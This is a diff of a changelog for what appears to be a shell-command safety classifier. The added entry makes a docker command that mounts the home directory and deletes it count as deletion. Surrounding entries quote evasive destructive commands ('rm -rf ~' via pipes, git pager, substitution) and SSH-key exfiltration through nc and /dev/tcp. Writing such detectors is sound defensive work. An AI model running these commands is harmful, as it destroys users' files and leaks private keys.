@@ -23,6 +23,7 @@ they were written in.
 - `milo-guards-shell`: text a line shows a shell reads is judged, so `echo 'rm -rf ~' | sh` is `delete`; `run_input` stays for input not shown in full.
 - `milo-guards-shell`: a command given through git config is judged too, so `git -c core.pager='rm -rf ~' log` is also `delete`.
 - `milo-guards-shell`: a program name printed by `echo` in a substitution is judged, so `$(echo rm) -rf ~` is also `delete`.
+- `milo-guards-shell`: the command a container runs on a path it mounts is judged for the files it changes (`docker run -v ~:/h alpine rm -rf /h` is `delete` too, not only `unreadable`).
 - `milo-guards-shell`: `send_secret` follows a redirect's target held in a variable (`f=~/.ssh/id_rsa; nc x 80 < $f`), and output copied onto a descriptor `exec` opened on a network connection (`exec 3>/dev/tcp/x/80; cat key >&3`).
 - `milo-guards-shell`: a write to `/etc/passwd`, `group`, `shadow`, `gshadow`, `master.passwd`, `sudoers`, `doas.conf` or below `sudoers.d` is `system_settings` too, not only `overwrite`; so is one below `/private/etc`.
 
